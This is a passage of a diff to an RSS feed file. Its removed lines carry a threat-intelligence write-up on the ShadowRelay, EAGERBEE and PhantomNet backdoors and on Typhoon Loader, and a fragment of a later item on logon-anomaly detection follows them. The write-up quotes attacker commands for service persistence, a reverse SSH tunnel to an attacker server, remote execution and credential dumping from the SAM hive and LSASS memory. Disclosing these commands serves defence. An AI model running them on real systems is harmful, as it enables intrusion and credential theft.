-reg add HKLM\SYSTEM\CurrentControlSet\Services\Ntmssvc\Parameters /v ServiceDll /t REG_EXPAND_SZ /d C:\Windows\System32\zomnet.dll
-reg add HKLM\SYSTEM\CurrentControlSet\Services\Ntmssvc\Parameters /v ServiceMain /t REG_SZ /d ServiceMain
-reg add HKLM\SYSTEM\CurrentControlSet\Services\Ntmssvc\Parameters /v ServiceDllUnloadOnStop /t REG_DWORD /d 1&lt;/pre&gt;&lt;p&gt;These findings allow us to link the ShadowRelay backdoor to the EAGERBEE implant and the HelloNet campaign.&lt;/p&gt;
-&lt;h4 id="post-exploitation-activity-through-shadowrelay"&gt;Post-exploitation activity through ShadowRelay&lt;/h4&gt;
-&lt;p&gt;Besides the commands above, used to install EAGERBEE as a service, we identified other commands that the attackers ran after gaining persistence in the infrastructure. We grouped all the commands we found into categories.&lt;/p&gt;
-&lt;h4 id="reconnaissance"&gt;Reconnaissance&lt;/h4&gt;
-&lt;pre&gt;net use
-net user &amp;lt;username&amp;gt; /do
-ping &amp;lt;domain name&amp;gt; -n 1
-tasklist
-ping -w 1 -n 1 &amp;lt;ip&amp;gt; | findstr "TTL="
-net group &amp;lt;group name&amp;gt; /do
-netstat -ano &amp;gt;&amp;gt;$temp\tmp.ini
-psping.exe -accepteula &amp;lt;ip&amp;gt;
-iplircmd.exe /I &amp;lt;node id&amp;gt;&lt;/pre&gt;&lt;p&gt;Along with standard commands, the attackers used &lt;code&gt;iplircmd.exe&lt;/code&gt;, an internal ViPNet tool for getting information about network nodes.&lt;/p&gt;
-&lt;h4 id="tunneling"&gt;Tunneling&lt;/h4&gt;
-&lt;p&gt;To access the compromised network through their own server, the attackers set up reverse SSH tunnels with a renamed plink client from the PuTTY suite. The executable was disguised under different names on different hosts:&lt;/p&gt;
-&lt;ul&gt;
-&lt;li&gt;anythink.exe;&lt;/li&gt;
-&lt;li&gt;mozproxy.exe;&lt;/li&gt;
-&lt;li&gt;frontpage.exe;&lt;/li&gt;
-&lt;li&gt;psagent.exe;&lt;/li&gt;
-&lt;li&gt;chromeupdate.exe;&lt;/li&gt;
-&lt;li&gt;pagent.exe.&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The attackers mostly used ports associated with common services, such as 3389, 8291, 443, and 80. The command for setting up a reverse SSH tunnel had the following format:&lt;/p&gt;
-&lt;p&gt;&lt;code&gt;&amp;lt;renamed plink&amp;gt; -C -N -R 8291:&amp;lt;local_ip&amp;gt;:8291 &amp;lt;username&amp;gt;@107.148.37[.]48 -P 58311 -pw &amp;lt;password&amp;gt;&lt;/code&gt;&lt;/p&gt;
-&lt;h4 id="lateral-movement"&gt;Lateral movement&lt;/h4&gt;
-&lt;p&gt;The attackers tried to remotely launch new ShadowRelay samples on other machines. The command for launching ShadowRelay had the following format:&lt;/p&gt;&lt;pre&gt;&amp;lt;executable name&amp;gt; &amp;lt;random 20-character hexadecimal parameter&amp;gt;&lt;/pre&gt;&lt;p&gt;As with the plink executables, the attackers gave ShadowRelay various names to disguise it as legitimate services and system components. Examples of detected file names:&lt;/p&gt;
-&lt;ul&gt;
-&lt;li&gt;SblUpdate64.exe;&lt;/li&gt;
-&lt;li&gt;EventMD.exe;&lt;/li&gt;
-&lt;li&gt;EventMg.exe;&lt;/li&gt;
-&lt;li&gt;Conexant.exe;&lt;/li&gt;
-&lt;li&gt;CryptoAxw.exe.&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;Remote execution commands on neighboring hosts:&lt;/p&gt;&lt;pre&gt;net use \\&amp;lt;ip&amp;gt; &amp;lt;password&amp;gt; /user:&amp;lt;username&amp;gt;
-schtasks /Create /S &amp;lt;ip&amp;gt; /U &amp;lt;username&amp;gt; /P &amp;lt;password&amp;gt; /SC ONCE /ST 19:00 /TN docker /TR &amp;lt;cmd&amp;gt; /RU system
-schtasks /run /S &amp;lt;ip&amp;gt; /U &amp;lt;username&amp;gt; /P &amp;lt;password&amp;gt; /TN docker
-wmic /node:&amp;lt;ip&amp;gt; /user:&amp;lt;username&amp;gt; /password:&amp;lt;password&amp;gt; process call create &amp;lt;cmd&amp;gt;
-wmic RDTOGGLE WHERE ServerName=&amp;lt;domain name&amp;gt; call SetAllowTSConnections 1&lt;/pre&gt;
-&lt;h4 id="credential-extraction"&gt;Credential extraction&lt;/h4&gt;
-&lt;pre&gt;reg add HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest /v UseLogonCredential /t REG_DWORD /d 1 /f
-reg save hklm\sam sabg.log
-proc.exe -ma 1140 -accepteula c:\windows\tasks\1.dmp&lt;/pre&gt;&lt;p&gt;(In the last command, &lt;code&gt;proc.exe&lt;/code&gt; is a renamed ProcDump utility used to dump process memory).&lt;/p&gt;
-&lt;h4 id="file-theft"&gt;File theft&lt;/h4&gt;
-&lt;p&gt;On one of the compromised systems, we found that the attackers had tried to steal documentation for specialized Russian software.&lt;/p&gt;&lt;pre&gt;C:\progra~1\winrar\rar.exe a -r -inul -m5 -hp&amp;lt;password&amp;gt; c:\users\&amp;lt;username&amp;gt;\tmp.dat z:\&amp;lt;software name&amp;gt;*.doc z:\&amp;lt;software name&amp;gt;*.xls z:\&amp;lt;software name&amp;gt;*.vsd* z:\&amp;lt;software name&amp;gt;*.pdf&lt;/pre&gt;
-&lt;h3 id="phantomnets-links-to-eagerbee-shadowrelay-and-the-hellonet-campaign"&gt;PhantomNet’s links to EAGERBEE, ShadowRelay, and the HelloNet campaign&lt;/h3&gt;
-&lt;p&gt;While investigating ShadowRelay activity, we also found that during the HelloNet campaign, the attackers deployed PhantomNet, a long-known modular backdoor, in memory. Since 2017, several Chinese-speaking groups, including Worok, CoughingDown, and IronHusky (TA428), have used it in targeted attacks on organizations across various industries. Below, we use two compromised hosts as examples to examine how PhantomNet was used and what the attackers did after exploitation.&lt;/p&gt;
-&lt;h4 id="post-exploitation-activity-through-hellobackdoor"&gt;Post-exploitation activity through HelloBackdoor&lt;/h4&gt;
-&lt;p&gt;On both infected hosts, the attackers placed two components:&lt;/p&gt;
-&lt;ul&gt;
-&lt;li style="list-style-type: none;"&gt;
-&lt;ul&gt;
-&lt;li&gt;HelloInjector (&lt;em&gt;C:\Program Files (x86)\InfoTeCS\VIPNet Update System\wtsapi32.dll&lt;/em&gt;)&lt;/li&gt;
-&lt;/ul&gt;
-&lt;/li&gt;
-&lt;/ul&gt;
-&lt;ul&gt;
-&lt;li style="list-style-type: none;"&gt;
-&lt;ul&gt;
-&lt;li&gt;HelloBackdoor (&lt;em&gt;C:\Program Files (x86)\InfoTeCS\ViPNet CSP\Rngsdkcfg.Exe&lt;/em&gt;)&lt;/li&gt;
-&lt;/ul&gt;
-&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;Shortly afterward, they launched HelloBackdoor (&lt;em&gt;C:\Program Files (x86)\InfoTeCS\ViPNet CSP\Rngsdkcfg.Exe&lt;/em&gt;, &lt;em&gt;MD5: 1BFE2B9493128574907A8279256A8BCC&lt;/em&gt;) on the system, which the attackers used to execute all further actions.&lt;/p&gt;
-&lt;h4 id="first-incident"&gt;First incident&lt;/h4&gt;
-&lt;p&gt;Some of this activity was mentioned in our &lt;a href="https://securelist.com/tr/hellonet-vipnet/120700/" rel="noopener noreferrer" target="_blank"&gt;post&lt;/a&gt; on the HelloNet campaign (see the “Detected TTPs” section). Below is a more detailed breakdown with comments.&lt;/p&gt;
-&lt;p&gt;In late May, the attackers ran the following commands through HelloBackdoor:&lt;/p&gt;
-&lt;p&gt;Reconnaissance commands:&lt;/p&gt;
-&lt;p&gt;&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165337/eagerbee-phantomnet3.png"&gt;&lt;img alt="" decoding="async" sizes="auto, (max-width: 742px) 100vw, 742px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165337/eagerbee-phantomnet3.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165337/eagerbee-phantomnet3.png 742w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165337/eagerbee-phantomnet3-300x80.png 300w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165337/eagerbee-phantomnet3-740x196.webp 740w" title="eagerbee-phantomnet3" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/a&gt;&lt;/p&gt;
-&lt;p&gt;Search for ViPNet key distribution packages:&lt;/p&gt;
-&lt;p&gt;&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165351/eagerbee-phantomnet4.png"&gt;&lt;img alt="" decoding="async" sizes="auto, (max-width: 961px) 100vw, 961px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165351/eagerbee-phantomnet4.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165351/eagerbee-phantomnet4.png 961w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165351/eagerbee-phantomnet4-300x54.png 300w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165351/eagerbee-phantomnet4-768x137.png 768w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165351/eagerbee-phantomnet4-740x132.webp 740w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165351/eagerbee-phantomnet4-800x143.webp 800w" title="eagerbee-phantomnet4" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/a&gt;&lt;/p&gt;
-&lt;p&gt;The attackers then copied the required files to the victim’s host and used &lt;code&gt;puh.exe&lt;/code&gt; (MD5: 6001829A128FE264B4403138700C11A8) to add the &lt;code&gt;autoit3.exe&lt;/code&gt; interpreter to the exclusion list of ViPNet Application Control, the component that monitors and controls the network activity of applications:&lt;/p&gt;
-&lt;p&gt;&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165414/eagerbee-phantomnet5.png"&gt;&lt;img alt="" decoding="async" sizes="auto, (max-width: 615px) 100vw, 615px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165414/eagerbee-phantomnet5.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165414/eagerbee-phantomnet5.png 615w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165414/eagerbee-phantomnet5-300x27.png 300w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165414/eagerbee-phantomnet5-600x56.webp 600w" title="eagerbee-phantomnet5" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/a&gt;&lt;/p&gt;
-&lt;p&gt;The &lt;code&gt;puh.exe&lt;/code&gt; utility is written in C++ and contains the following help text in its strings:&lt;/p&gt;&lt;pre&gt;Usage: %s [add|del] path [white|black]&lt;/pre&gt;&lt;p&gt;To add a file to the exclusions, it uses undocumented COM API calls to ViPNet components. Similar functionality was seen as early as in the &lt;a href="https://rt-solar.ru/solar-4rays/blog/5487/" rel="noopener noreferrer" target="_blank"&gt;2021 attacks through ViPNet&lt;/a&gt;, but at that time, the attackers sent IOCTL codes to the &lt;code&gt;ITCSRF.sys&lt;/code&gt; driver. This shows that the attackers continue to study ViPNet software in depth and keep finding new ways to achieve their goals.&lt;/p&gt;
-&lt;p&gt;Next, the attackers launched the PhantomNet backdoor:&lt;/p&gt;
-&lt;p&gt;&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165559/eagerbee-phantomnet6.png"&gt;&lt;img alt="" decoding="async" sizes="auto, (max-width: 504px) 100vw, 504px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165559/eagerbee-phantomnet6.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165559/eagerbee-phantomnet6.png 504w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165559/eagerbee-phantomnet6-300x17.png 300w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165559/eagerbee-phantomnet6-500x29.png 500w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165559/eagerbee-phantomnet6-480x29.webp 480w" title="eagerbee-phantomnet6" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/a&gt;&lt;/p&gt;
-&lt;p&gt;We don’t know the contents of &lt;code&gt;C:\Windows\data.dat&lt;/code&gt;, but our telemetry recorded the PhantomNet backdoor in memory, as well as the files &lt;code&gt;path&lt;/code&gt; and &lt;code&gt;SysConfig.dat&lt;/code&gt; appearing in the &lt;code&gt;%ALLUSERSPROFILE%&lt;/code&gt; directory around the time the command was executed. Based on these signs, we can assume with high confidence that the command was used to launch PhantomNet.&lt;/p&gt;
-&lt;p&gt;Later, the attackers ran &lt;code&gt;pagent.exe&lt;/code&gt; (a renamed plink utility) several times to set up a reverse SSH tunnel:&lt;/p&gt;
-&lt;p&gt;&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165727/eagerbee-phantomnet7.png"&gt;&lt;img alt="" decoding="async" sizes="auto, (max-width: 915px) 100vw, 915px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165727/eagerbee-phantomnet7.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165727/eagerbee-phantomnet7.png 915w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165727/eagerbee-phantomnet7-300x16.png 300w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165727/eagerbee-phantomnet7-768x42.png 768w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165727/eagerbee-phantomnet7-740x40.webp 740w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165727/eagerbee-phantomnet7-800x44.webp 800w" title="eagerbee-phantomnet7" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/a&gt;&lt;/p&gt;
-&lt;p&gt;The attackers targeted IP addresses in the ViPNet virtual address space, with 443 as the destination port.&lt;/p&gt;
-&lt;h4 id="second-incident"&gt;Second incident&lt;/h4&gt;
-&lt;p&gt;In the second infrastructure, we found that the attackers’ activity also began with HelloBackdoor. The full timeline of their actions is shown in the figure below:&lt;/p&gt;
-&lt;div id="attachment_122161" style="width: 1387px;"&gt;&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165750/eagerbee-phantomnet8.png"&gt;&lt;img alt="Attacker activity in the second incident" aria-describedby="caption-attachment-122161" decoding="async" sizes="auto, (max-width: 1377px) 100vw, 1377px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165750/eagerbee-phantomnet8.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165750/eagerbee-phantomnet8.png 1377w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165750/eagerbee-phantomnet8-300x176.png 300w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165750/eagerbee-phantomnet8-1024x602.png 1024w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165750/eagerbee-phantomnet8-768x452.png 768w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165750/eagerbee-phantomnet8-595x350.webp 595w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165750/eagerbee-phantomnet8-740x435.webp 740w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165750/eagerbee-phantomnet8-476x280.webp 476w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02165750/eagerbee-phantomnet8-800x471.webp 800w" title="eagerbee-phantomnet8" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/a&gt;&lt;p id="caption-attachment-122161"&gt;Attacker activity in the second incident&lt;/p&gt;&lt;/div&gt;
-&lt;p&gt;In late May 2026, the attackers used HelloBackdoor to download and launch the PhantomNet backdoor. Two days later, the RemoteShell plugin was used to upload a BAT script to the host: &lt;code&gt;C:\Windows\InstallRU.cmd&lt;/code&gt;.&lt;/p&gt;
-&lt;p&gt;The next day, as in the examples above, the attackers began running a renamed copy of the legitimate plink client (under the name &lt;code&gt;pagent.exe&lt;/code&gt;) to set up a reverse SSH tunnel. They tried to reach TCP port 443 on internal hosts in the compromised infrastructure through the same server used in the first incident.&lt;/p&gt;
-&lt;p&gt;In early June 2026, the attackers launched an unknown malware, &lt;code&gt;vmtools.exe&lt;/code&gt; (MD5: 05F52C204D17E8E77C49307B20ED51F0):&lt;/p&gt;&lt;pre&gt;C:\Windows\cursors\vmtools.exe --dat_file ig.tp --dat_key "Pd+RYq9ke3falXU6fxr9dfLHre1Ngtms"&lt;/pre&gt;&lt;p&gt;(The contents of the files could not be determined).&lt;/p&gt;
-&lt;p&gt;In mid-June 2026, the attackers deployed a previously undocumented loader, &lt;code&gt;tsvipsrv.dll (MD5: 6A63D036581E091260E959F2821A7BAF)&lt;/code&gt;, which we named Typhoon Loader – more on this in the next section.&lt;/p&gt;
-&lt;p&gt;In early July 2026, they installed ShadowRelay, protected with VMProtect, at &lt;code&gt;C:\Program Files\Sobol\SblUpdate64.exe&lt;/code&gt;.&lt;/p&gt;
-&lt;p&gt;Two days later, the attackers used the PhantomNet RemoteShell plugin to launch the previously deployed ShadowRelay with the following command:&lt;/p&gt;&lt;pre&gt;wmic process call create "cmd /c c:\progra~1\sobol\SblUpdate64.exe 0087aefedb61f3a53b2c"&lt;/pre&gt;
-&lt;h4 id="typhoon-loader"&gt;Typhoon Loader&lt;/h4&gt;
-&lt;p&gt;Typhoon Loader is &lt;strong&gt;protected with VMProtect and&lt;/strong&gt; designed to fetch shellcode from a C2 server. It reflectively loads its own image through the &lt;code&gt;EnumSystemGeoID&lt;/code&gt; callback function. On subsequent runs, it reads its configuration from &lt;code&gt;C:\Windows\Fonts\HOTTOWER.TTF&lt;/code&gt;: the port, the IP address &lt;code&gt;176.32.39[.]195&lt;/code&gt;, and API function hashes calculated with a modified djb2 algorithm.&lt;/p&gt;
-&lt;div id="attachment_122162" style="width: 885px;"&gt;&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170114/eagerbee-phantomnet9.png"&gt;&lt;img alt="Modified djb2 algorithm" aria-describedby="caption-attachment-122162" decoding="async" sizes="auto, (max-width: 875px) 100vw, 875px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170114/eagerbee-phantomnet9.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170114/eagerbee-phantomnet9.png 875w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170114/eagerbee-phantomnet9-300x168.png 300w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170114/eagerbee-phantomnet9-768x430.png 768w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170114/eagerbee-phantomnet9-270x150.png 270w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170114/eagerbee-phantomnet9-625x350.webp 625w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170114/eagerbee-phantomnet9-740x414.webp 740w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170114/eagerbee-phantomnet9-500x280.webp 500w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170114/eagerbee-phantomnet9-800x448.webp 800w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170114/eagerbee-phantomnet9-160x90.webp 160w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170114/eagerbee-phantomnet9-480x270.webp 480w" title="eagerbee-phantomnet9" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/a&gt;&lt;p id="caption-attachment-122162"&gt;Modified djb2 algorithm&lt;/p&gt;&lt;/div&gt;
-&lt;p&gt;The loader connects to the C2 server over a custom binary protocol on top of raw TCP. Instead of ws2_32 functions, it makes direct low-level &lt;code&gt;NtDeviceIoControlFile&lt;/code&gt; calls with the AFD_RECV and AFD_SEND IOCTL codes.&lt;/p&gt;
-&lt;div id="attachment_122164" style="width: 576px;"&gt;&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170203/eagerbee-phantomnet10.png"&gt;&lt;img alt="Message to the C2 server" aria-describedby="caption-attachment-122164" decoding="async" sizes="auto, (max-width: 566px) 100vw, 566px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170203/eagerbee-phantomnet10.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170203/eagerbee-phantomnet10.png 566w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170203/eagerbee-phantomnet10-300x236.png 300w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170203/eagerbee-phantomnet10-445x350.webp 445w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170203/eagerbee-phantomnet10-356x280.webp 356w" title="eagerbee-phantomnet10" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/a&gt;&lt;p id="caption-attachment-122164"&gt;Message to the C2 server&lt;/p&gt;&lt;/div&gt;
-&lt;p&gt;If the connection fails, it keeps retrying in an infinite loop.&lt;/p&gt;
-&lt;h4 id="timeline-of-phantomnet-development-names-and-attribution"&gt;Timeline of PhantomNet development, names, and attribution&lt;/h4&gt;
-&lt;p&gt;Before we look at the new features of the PhantomNet backdoor, let us trace the history of its names and attribution in the diagram below.&lt;/p&gt;
-&lt;div id="attachment_122165" style="width: 2036px;"&gt;&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170243/eagerbee-phantomnet11.png"&gt;&lt;img alt="Timeline of PhantomNet backdoor development and attribution" aria-describedby="caption-attachment-122165" decoding="async" sizes="auto, (max-width: 2026px) 100vw, 2026px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170243/eagerbee-phantomnet11.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170243/eagerbee-phantomnet11.png 2026w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170243/eagerbee-phantomnet11-300x137.png 300w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170243/eagerbee-phantomnet11-1024x469.png 1024w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170243/eagerbee-phantomnet11-768x351.png 768w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170243/eagerbee-phantomnet11-1536x703.png 1536w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170243/eagerbee-phantomnet11-765x350.webp 765w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170243/eagerbee-phantomnet11-740x339.webp 740w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170243/eagerbee-phantomnet11-612x280.webp 612w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02170243/eagerbee-phantomnet11-800x366.webp 800w" title="eagerbee-phantomnet11" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/a&gt;&lt;p id="caption-attachment-122165"&gt;Timeline of PhantomNet backdoor development and attribution&lt;/p&gt;&lt;/div&gt;
-&lt;p&gt;Public research on PhantomNet activity appears above the timeline. Below it, in the dotted box, are our own private reports, available to customers of the Kaspersky Threat Intelligence Reporting service. To learn more, contact us at &lt;a href="mailto:intelreports@kaspersky.com" rel="noopener noreferrer" target="_blank"&gt;intelreports@kaspersky.com&lt;/a&gt;.&lt;/p&gt;
-&lt;p&gt;According to &lt;a href="https://jp.security.ntt/insights_resources/tech_blog/102glv5" rel="noopener noreferrer" target="_blank"&gt;research by NTT Security&lt;/a&gt;, the earliest PhantomNet samples were uploaded to VirusTotal as far back as March 2017, and a new version named SManager appeared in December 2020. The name was expected to stick for later versions of this modular backdoor. However, that same December, ESET researchers published &lt;a href="https://www.welivesecurity.com/2020/12/17/operation-signsight-supply-chain-attack-southeast-asia/" rel="noopener noreferrer" target="_blank"&gt;a report&lt;/a&gt; on a supply chain attack in Vietnam. They chose to use the original name, PhantomNet, because it had appeared in earlier versions of the malware.&lt;/p&gt;
-&lt;p&gt;In October 2023, Elastic researchers published a &lt;a href="https://www.elastic.co/security-labs/introducing-the-ref5961-intrusion-set" rel="noopener noreferrer" target="_blank"&gt;report&lt;/a&gt; on the REF5961 group’s activity and the EAGERBEE backdoor. During their analysis, they also identified the DOWNTOWN modular implant and noted its technical similarities to SManager/PhantomNet, particularly in its plugin architecture and in how certain functions were built.&lt;/p&gt;
-&lt;p&gt;Later, in June 2024, Sophos researchers investigating &lt;a href="https://www.sophos.com/en-us/blog/operation-crimson-palace-a-technical-deep-dive" rel="noopener noreferrer" target="_blank"&gt;Operation Crimson Palace&lt;/a&gt; reported that PhantomNet had been used in attacks on a government organization in Southeast Asia. The report also explicitly mentioned its alternative names: SManager and DOWNTOWN.&lt;/p&gt;
-&lt;p&gt;In January 2025, we published &lt;a href="https://securelist.com/eagerbee-backdoor/115175/" rel="noopener noreferrer" target="_blank"&gt;research&lt;/a&gt; on EAGERBEE attacks against organizations in the Middle East. In addition to EAGERBEE, we found a modular backdoor there that we track as Core Module, which belongs to the PhantomNet/SManager family. We have historically linked it to the Chinese-speaking group CoughingDown.&lt;/p&gt;
-&lt;p&gt;In the same publication, we presented additional evidence of a possible link between EAGERBEE and CoughingDown:&lt;/p&gt;
-&lt;ul&gt;
-&lt;li&gt;Both backdoors were launched through Windows services created on the same day with the same web shell.&lt;/li&gt;
-&lt;li&gt;One of the Core Module C2 servers had previously been reported by other researchers as an EAGERBEE command-and-control server.&lt;/li&gt;
-&lt;/ul&gt;</content:encoded>
-      <guid isPermaLink="false">https://securelist.com/eagerbee-phantomnet-2026-backdoors-hellonet/122145/</guid>
-      <category>cyber</category>
-      <category>GReAT research</category>
-      <category>Malware descriptions</category>
-      <category>HelloNet</category>
-      <pubDate>Thu, 03 Dec 2026 07:00:00 +0000</pubDate>
-    <media:thumbnail url="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02205342/eagerbee-phantomnet-backdoors-hellonet_securelist-featured_1200x600_x2-990x400.jpg" /><media:content url="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02205342/eagerbee-phantomnet-backdoors-hellonet_securelist-featured_1200x600_x2-990x400.jpg" medium="image" type="image/jpeg" /><dc:creator>Anton Kargin, Konstantin Isakov</dc:creator></item>
     <item>
       <title>Kaspersky Security Bulletin 2026. Statistics</title>
       <link>https://securelist.com/kaspersky-security-bulletin-2026-statistics/122209/</link>
@@ -515,7 +147,7 @@ AND ((match(DeviceCustomString4,'(?i)(findstr|reg\s+query).*AutoGenKeys') OR mat
 &lt;li&gt;New hosts: out of all the hosts a user logs on to, we track new ones that the user has not logged on to before.&lt;/li&gt;
 &lt;/ol&gt;
 &lt;p&gt;We searched Windows events with IDs 4624 (successful logon) and 4625 (failed logon). From these events, we selected only network logons, that is, events with a LogonType value of 3 or 10.&lt;/p&gt;
-&lt;div data-id="3676"&gt;&lt;div&gt;&lt;div&gt;&lt;img alt="" decoding="async" sizes="auto, (max-width: 709px) 100vw, 709px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185646/ml-algorithm-for-detecting1.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185646/ml-algorithm-for-detecting1.png 709w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185646/ml-algorithm-for-detecting1-243x300.png 243w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185646/ml-algorithm-for-detecting1-284x350.webp 284w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185646/ml-algorithm-for-detecting1-227x280.webp 227w" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/div&gt;&lt;div&gt;&lt;img alt="Sample Windows events with IDs 4624 and 4625" decoding="async" sizes="auto, (max-width: 419px) 100vw, 419px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185709/ml-algorithm-for-detecting2.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185709/ml-algorithm-for-detecting2.png 419w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185709/ml-algorithm-for-detecting2-237x300.png 237w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185709/ml-algorithm-for-detecting2-277x350.webp 277w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185709/ml-algorithm-for-detecting2-221x280.webp 221w" width="300" 